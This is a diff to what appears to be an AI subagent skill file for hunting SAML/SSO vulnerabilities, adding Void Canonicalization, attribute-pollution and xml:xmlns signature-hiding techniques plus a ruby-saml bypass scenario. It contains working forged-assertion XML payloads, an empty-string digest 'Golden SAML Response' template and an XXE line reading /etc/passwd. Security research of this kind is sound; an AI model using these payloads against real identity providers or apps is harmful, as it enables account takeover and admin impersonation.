@@ -1,5 +1,5 @@
 ---
-description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW1-XSW8) — modify Assertion while keeping Signature valid, comment injection in NameID, signature stripping, certificate faking, token recipient confusion across SPs, XSLT transformation before sig validation, XXE in assertion, NameID manipulation, key confusion, audience-restriction bypass, replay attack. Tools: SAML Raider Burp extension, samlmagic. Detection: /saml endpoint, /Shibboleth.sso, /sso/saml/, ADFS. Validate: account takeover via altered NameID, admin role injection via AttributeStatement. Real examples on Auth0, Okta, Microsoft, custom SAML. Use when hunting SSO flows, when AssertionConsumerService is reachable, chaining IdP-trust to SP-impersonation."
+description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW1-XSW8) — modify Assertion while keeping Signature valid, comment injection in NameID, signature stripping, certificate faking, token recipient confusion across SPs, XSLT transformation before sig validation, XXE in assertion, NameID manipulation, key confusion, audience-restriction bypass, replay attack, attribute pollution (ID vs samlp:ID order-dependent xmlGetProp), REXML xml:xmlns reserved-prefix confusion without DTDs, Void Canonicalization (relative namespace URI → c14n error → empty-string digest), Golden SAML Response, signed-error-response / WS-Fed metadata as signature seeds, php-saml/xmlseclibs c14n bypass. Tools: SAML Raider Burp extension, samlmagic, d0ge/XSW toolkit. Tools: SAML Raider Burp extension, samlmagic. Detection: /saml endpoint, /Shibboleth.sso, /sso/saml/, ADFS. Validate: account takeover via altered NameID, admin role injection via AttributeStatement. Real examples on Auth0, Okta, Microsoft, custom SAML. Use when hunting SSO flows, when AssertionConsumerService is reachable, chaining IdP-trust to SP-impersonation."
 mode: subagent
 permission:
   read: allow
@@ -144,7 +144,7 @@ SAML 2.0 is an XML-based federated identity protocol. An **Identity Provider (Id
 - **Recipient / audience confusion** — missing `Recipient`/`AudienceRestriction` checks allow a response minted for SP-A to be replayed at SP-B (High)
 - **Replay** — no consumed-assertion-ID caching → re-POST a captured `SAMLResponse` days later (High)
 - **Admin role injection via AttributeStatement** — with JIT provisioning, an injected `<saml:Attribute>` claiming `role=admin` provisions an admin account (the pay-off step for any signature bypass; Critical)
-- **XSLT / canonicalization / parser-differential abuse** — digest↔signature link broken via Void Canonicalization (empty-string digest), transform injection, or REXML-vs-Nokogiri disagreement (Critical)
+- **XSLT / canonicalization / parser-differential abuse** — digest↔signature link broken via Void Canonicalization (relative namespace URI `xmlns:ns="1"` → libxml2 c14n error → Nokogiri returns empty string → digest over SHA-256 empty), attribute pollution (order-dependent `xmlGetProp`/`getNamedItem` on colliding `ID`/`samlp:ID`), REXML `xml:xmlns` reserved-prefix confusion, transform injection, or REXML-vs-Nokogiri disagreement (Critical — Fedotkin, PortSwigger)
 - **IdP-initiated / unsolicited flow abuse** — no `InResponseTo` → drive the flow without a request binding (High)
 
 **Asset types that pay most:**
@@ -167,6 +167,9 @@ Base64 SAMLResponse POST bodies to ACS endpoints
 SAMLResponse beginning with XML (<samlp:Response ...) after base64 -d
 Federation metadata endpoints (attacker-usable SIGNED seed docs):
   /federationmetadata/2007-06/federationmetadata.xml (Azure AD), GetFederationMetadata (ADFS)
+  Okta / Entra ID WS-Fed metadata (publicly signed by default; ~85% of SSO users; d0ge/XSW + Fedotkin seed sources)
+  Signed error responses: send malformed AuthnRequest (ID/IssueInstant/Version=INVALID) → IdP may issue signed error
+  SAML metadata with ?sign=true appended (some IdPs expose signed metadata only on this param)
 ```
 
 **Error / fingerprint signals:**
@@ -182,6 +185,7 @@ XML parse error, xslt error, "document is empty", c14n errors (canonicalization 
 - Removing `<ds:Signature>` changes the error (signature enforcement probed)
 - Editing NameID to a victim and getting their session (no binding / comment truncation)
 - `_session` cookie / 302 into the app vs generic error page after a crafted response
+- Attribute-order flip on Response (ID="1" samlp:ID="2" vs reverse) changes which value a namespace-agnostic getter returns — libxml2 and REXML pick OPPOSITE winners when a prefix is present; if sig-check and business logic use different getters, this is the split
 
 ---
 
@@ -261,8 +265,18 @@ echo "$SAML" | base64 -d | python3 -c "import sys,zlib; print(zlib.decompress(sy
 ```bash
 # ruby-saml parser differential: craft input so REXML and Nokogiri resolve DIFFERENT elements
 # for the same XPath (//ds:Signature, //ds:DigestValue) — CVE-2025-25291/92, CVE-2024-45409.
-# Void Canonicalization: cause c14n to error → Nokogiri returns EMPTY STRING → digest over
-# SHA-256("") = 47DEQpj8HBSa+/TImW+5JCeuQeRkm5NMpJWZG3hSuFU= → reuse a precomputed empty-string sig.
+# Void Canonicalization (Fedotkin, PortSwigger): declare a RELATIVE namespace URI
+#   <samlp:Response xmlns:ns="1"> — still well-formed XML, but libxml2 c14n ERRORS on it.
+#   Nokogiri canonicalization silently returns "" on that error → DigestValue over SHA-256("") =
+#   47DEQpj8HBSa+/TImW+5JCeuQeRkm5NMpJWZG3hSuFU= → pair with a precomputed empty-string SignatureValue
+#   ("Golden SAML Response": message that ALWAYS passes sig validation regardless of assertion claims).
+# Attribute pollution: <samlp:Response ID="attack" samlp:ID="ID"> + <Assertion ID="#ID"/> inside Extensions
+#   + <Assertion ID="evil"/> — sig module and biz-logic disagree on which ID was signed (order-dependent xmlGetProp).
+# REXML xml:xmlns (no DTD needed): <Signature xml:xmlns='http://www.w3.org/2000/09/xmldsig#'/> or
+#   <Parent xmlns='...xmldsig#'><Child xml:xmlns='#anything'><Signature/></Child></Parent> — visible to Nokogiri,
+#   hidden from REXML //ds:Signature XPath (or vice versa) → split signature-detection logic.
+# Seed sources WITHOUT a real SAMLResponse: signed federation/WS-Fed metadata (Entra/Okta);
+#   metadata?sign=true; signed IdP ERROR responses to a malformed AuthnRequest.
 # XXE: inject <!DOCTYPE Response [<!ENTITY xxe SYSTEM "file:///etc/passwd">]> before base64.
 # XSLT/transform swap: alter Reference/Transforms to run a malicious transform before digest.
 # 11. Test signed federation metadata (Azure AD/ADFS) as the SIGNED SEED document — the
@@ -282,7 +296,33 @@ XSW5  change value in signed Assertion + append signature-stripped original copy
 XSW6  same, copy inserted after the original signature
 XSW7  forged unsigned assertion inside samlp:Extensions / saml:Extensions
 XSW8  forged copy inside ds:Object (of the Response-level signature)
-Other: saml:SubjectConfirmationData, saml:Advice, any xs:any extension slot
+Other: saml:SubjectConfirmationData, saml:Advice, samlp:StatusDetail (appears BEFORE Signature in valid schema), any xs:any extension slot
+
+**Attribute-pollution / Void-C14n / xml:xmlns payloads (Fedotkin):**
+```
+# Attribute pollution (order picks winner):
+<samlp:Response ID="attack" samlp:ID="ID">
+  <Signature><Reference URI="#ID"/></Signature>
+  <samlp:Extensions><Assertion ID="#ID"/></samlp:Extensions>
+  <Assertion ID="evil"/>
+</samlp:Response>
+# Flip attribute order → libxml2 xmlGetProp and REXML attributes['ID'] pick opposite values.
+
+# REXML namespace confusion WITHOUT DTD (reserved xml prefix):
+<Signature xml:xmlns='http://www.w3.org/2000/09/xmldsig#'/>
+# or hide from //ds:Signature:
+<Parent xmlns='http://www.w3.org/2000/09/xmldsig#'><Child xml:xmlns='#anything'><Signature/></Child></Parent>
+
+# Void Canonicalization trigger + Golden SAML Response:
+<samlp:Response xmlns:ns="1">
+  <samlp:Extensions><Parent xmlns="http://www.w3.org/2000/09/xmldsig#"><Child xml:xmlns="#other"><Signature><SignedInfo>REAL</SignedInfo></Signature></Child></Parent></samlp:Extensions>
+  <Assertion><Signature><SignedInfo>EMPTY DIGEST</SignedInfo></Signature></Assertion>
+</samlp:Response>
+# SHA-256("") = 47DEQpj8HBSa+/TImW+5JCeuQeRkm5NMpJWZG3hSuFU=  (reuse precomputed empty-string sig)
+
+# Seed: signed error response to malformed AuthnRequest:
+<samlp:AuthnRequest xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol" ID="INVALID" IssueInstant="INVALID" Version="INVALID"/>
+```
 ```
 
 **NameID / attribute payloads:**
@@ -306,9 +346,11 @@ or provisions a new account with attacker-chosen role (302 into app).
 # Confirmed replay:
 exact same SAMLResponse re-submitted and accepted twice (no InResponseTo/ID caching).
 
-# Confirmed parser differential / Void Canonicalization:
-response that triggers the REXML-vs-Nokogiri element disagreement or an empty-string digest
-is accepted → session for the attacker-chosen identity.
+# Confirmed parser differential / Void Canonicalization / attribute pollution:
+response that triggers the REXML-vs-Nokogiri element disagreement, an order-dependent ID flip,
+an xml:xmlns-hidden Signature, or an empty-string digest (relative-URI c14n error) is accepted
+→ session for the attacker-chosen identity. A "Golden SAML Response" passes sig validation
+regardless of how you mutate the assertion claims afterward.
 
 # FAILED (not a finding): an error page after an XSW/mutation attempt.
 ```
@@ -326,7 +368,7 @@ is accepted → session for the attacker-chosen identity.
 3. **Document-`KeyInfo` trust** — SP trusts a key embedded in the document rather than a static configured key selector (CVE-2023-48703).
 4. **Comment / canonicalization mishandling** — DOM-traversal truncates at comments that canonicalization stripped pre-signing, so NameID can be truncated into a victim's (CVE-2017-11427/28/29/30, CVE-2018-0489, CVE-2018-5387, CVE-2018-7340).
 5. **Missing recipient/audience binding and replay caching** — no `AudienceRestriction`/Recipient check (CVE-2022-23600), no consumed-assertion-ID cache (H1 #888930), weak `InResponseTo` correlation (CVE-2026-49284).
-6. **Digest/signature two-pass disconnect** — canonicalization errors, XSLT transforms, and Void Canonicalization break the digest↔signature binding (empty-string digest).
+6. **Digest/signature two-pass disconnect** — canonicalization errors, XSLT transforms, and Void Canonicalization break the digest↔signature binding. Fedotkin (PortSwigger): a RELATIVE namespace URI (`xmlns:ns="1"`) is well-formed XML but makes libxml2 c14n fail; Nokogiri returns "" instead of failing securely → digest over SHA-256(""); a Golden SAML Response then always validates. Related: attribute pollution (`ID` vs `samlp:ID`, order-dependent `xmlGetProp`/`getNamedItem`) and REXML `xml:xmlns` reserved-prefix confusion split sig-check from biz-logic without any DTD (DTDs blocked by safe_load_xml). Affected: ruby-saml ≤1.12.4 (fixed 1.18.0), php-saml, Rob Richards xmlseclibs (fixed 3.1.4); NOT affected: XMLSec Library, Shibboleth xmlsectool.
 7. **Unsolicited / IdP-initiated assertion acceptance** — ACS accepts a fresh assertion with no `InResponseTo`, bypassing request-binding checks.
 
 ---
@@ -338,7 +380,10 @@ is accepted → session for the attacker-chosen identity.
 - **Comment injection** — insert `<!--x-->` into a NameID you legitimately control to truncate it into a victim's (`john_doe`→`john`); "just changing seven characters".
 - **Attacker-supplied cert** — self-sign the assertion and embed your own key in `KeyInfo`; also test whether the SP shells to `xmlsec1` without key-data restrictions.
 - **Parser-differential crafting** — feed documents where REXML and Nokogiri (or libxml2 vs a DOM walk) resolve different elements for the same XPath; smuggle forged `DigestValue` into `samlp:Extensions` for the doc-wide `//ds:DigestValue` lookup.
-- **Void Canonicalization** — trigger a c14n error to get the empty-string digest and reuse a precomputed empty-string signature, or force an exception to skip hash checks.
+- **Void Canonicalization** — declare a relative namespace URI (`xmlns:ns="1"`) to force a libxml2 c14n error; Nokogiri returns "" → digest over SHA-256(""); pair with a precomputed empty-string SignatureValue (Golden SAML Response). Works without DTDs (DTDs blocked by safe_load_xml). Affected: ruby-saml ≤1.12.4, php-saml, xmlseclibs ≤3.1.3; NOT: XMLSec, xmlsectool.
+- **Attribute pollution** — put colliding `ID` and `samlp:ID` (or any simple-name duplicate) on the same element; libxml2 `xmlGetProp`/Nokogiri `node['ID']`/PHP `getNamedItem` and REXML `attributes['ID']` pick winners based on attribute ORDER (and REXML picks the OPPOSITE winner when a prefix is present). Point the Signature Reference at one ID while business logic reads the other.
+- **REXML xml:xmlns reserved-prefix confusion (no DTD)** — REXML treats `xmlns`/`xml` as ordinary attributes; `<Signature xml:xmlns="...xmldsig#"/>` or `<Parent xmlns="...xmldsig#"><Child xml:xmlns="#x"><Signature/></Child></Parent>` makes the Signature visible to Nokogiri but invisible to REXML `//ds:Signature` (or vice versa) → split detection.
+- **Seed without a real SAMLResponse** — signed federation/WS-Fed metadata (Entra ID / Okta publish signed by default; ~85% of SSO users), `metadata?sign=true`, or a signed IdP ERROR response to a malformed AuthnRequest (`ID/IssueInstant/Version=INVALID`). The error response can itself carry a void-c14n empty-string digest.
 - **Recipient/audience swapping** — point `Recipient`/`AudienceRestriction` at a second SP and replay; strip `Conditions` entirely.
 - **Signed metadata as seed** — use any signed federation-metadata XML (Azure AD/ADFS/PingFederate) as the trusted signature seed for a wrapped/forged assertion.
 - **`InResponseTo` / IdP-selection bypass** — combine an unsigned `Response/InResponseTo` with a signed assertion lacking its own `InResponseTo` (CVE-2026-49284).
@@ -378,6 +423,8 @@ Severity guide: SAML auth bypass with admin provisioning (Critical, CVSS 9.8/10.
 
 **Scenario F — OpenAM fail-open signature check (CVE-2023-37471).** `isSignatureValid` only ran `if (response.isSigned())` and `signed` defaulted to false — omit the signature entirely and forge a session cookie (`iPlanetDirectoryPro`) as any user including admin. Lesson: probe the "no signature at all" request before any crypto attack.
 
+**Scenario G — ruby-saml 1.12.4 full auth bypass via Void Canonicalization (Fedotkin, PortSwigger Research, "The Fragile lock").** The DTD patches in 1.12.4 did not fix the two-parser architecture (REXML extracts DigestValue/SignatureValue; Nokogiri computes digests). Chain: (1) grab any IdP-signed XML — public WS-Fed metadata (Entra/Okta), `metadata?sign=true`, or a signed error response to a malformed AuthnRequest; (2) insert the enveloped Signature into a schema-legal pre-Signature slot (`samlp:Extensions` or `samlp:StatusDetail`); (3) hide the real Signature from REXML `//ds:Signature` via `xml:xmlns` reserved-prefix confusion (no DTD needed — DTDs blocked by safe_load_xml); (4) leave a fake Signature on the Assertion with DigestValue = SHA-256("") = `47DEQpj8HBSa+/TImW+5JCeuQeRkm5NMpJWZG3hSuFU=`; (5) trigger Void Canonicalization with `xmlns:ns="1"` (relative URI → libxml2 c14n error → Nokogiri returns empty string) so the digest is computed over empty input and matches; (6) attacker mutates Assertion claims freely — the response always validates (Golden SAML Response). Real-world engagement chained this with Gareth Heyes' "Splitting the Email Atom" parser discrepancy to forge the Response, create an account, and bypass authentication. php-saml and Rob Richards xmlseclibs (≤3.1.3) also vulnerable; XMLSec and Shibboleth xmlsectool are not. Automated via d0ge/XSW Burp extension (SAML Raider integration pending). Lesson: incremental XML patches are insufficient when sig-check and biz-logic still run on different parsers.
+
 ---
 
 ## Disclosed Report Citations
@@ -411,6 +458,7 @@ Distilled from 11 verified public HackerOne SAML disclosures and 27 verified CVE
 - **CVE-2024-12093** — GitLab: improper XPath validation lets modified SAML response bypass 2FA (H1 #2851261).
 - **CVE-2025-23369** — GHES: libxml2 quirks → authenticated user spoofs signatures for other internal accounts. 7.6.
 - **CVE-2025-25291 / 25292** — ruby-saml ≤ 1.17.0: REXML-vs-Nokogiri parser-differential auth bypasses. Fixed 1.18.0.
+- **ruby-saml ≤1.12.4 Void Canonicalization (Fedotkin 2025, no CVE assigned in source; disclosed 29 Apr)** — relative-URI c14n error → empty-string digest + xml:xmlns Signature hiding + attribute-pollution ID split; fixed 1.18.0. php-saml and Rob Richards xmlseclibs ≤3.1.3 same c14n bug (xmlseclibs fixed 3.1.4, 8 Dec). XMLSec / Shibboleth xmlsectool NOT vulnerable. Predecessor: CVE-2025-25292 SAML Raider exploit (no longer well-formed); CVE-2025-23369 GHES libxml2 quirks (now blocked by safe_load_xml entities/doctypes restriction).
 - **CVE-2025-27773** — SimpleSAMLphp saml2: HTTP-Redirect binding signature confusion → unsigned message accepted. 8.6.
 - **CVE-2025-66475** — SimpleSAMLphp/xmlseclibs: libxml2 signature bypass → fabricated response accepted.
 - **CVE-2026-1190** — Keycloak SAML brokering: `NotOnOrAfter` in `SubjectConfirmationData` not checked → replay-window widening DoS.
@@ -446,7 +494,8 @@ This gate prevents "error page after an XSW attempt" and decode-only false posit
 - **`hunt-xxe`** — SAMLRequest/SAMLResponse are attacker-controlled XML; XXE and OOB file reads apply to pre-validation parsing.
 - **`hunt-ssti` / `hunt-markup-injection`** — XSLT/transform abuse and canonicalization tricks share technique space.
 - **`hunt-session`** — the forged session (from a SAML assertion) persists and is the target of session-invalidation checks.
-- **`security-arsenal`** — SAML Raider XSW sweep, base64/DEFLATE decode, xmlsec1 usage.
+- **`security-arsenal`** — SAML Raider XSW sweep, base64/DEFLATE decode, xmlsec1 usage, d0ge/XSW toolkit (github.com/d0ge/XSW) for automated attribute-pollution / Void-C14n / xml:xmlns exploitation; SAML Raider integration pending per Fedotkin 2025.
+- **`hunt-auth-bypass`** — cross-ref for the non-XML differential cousins and parser-differential stockpile methodology; this skill owns the full SAML/XSW/Void-C14n depth.
 - **`wstg`** — WSTG-ATHN-05 (SAML-based SSO authentication) is the governing test; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
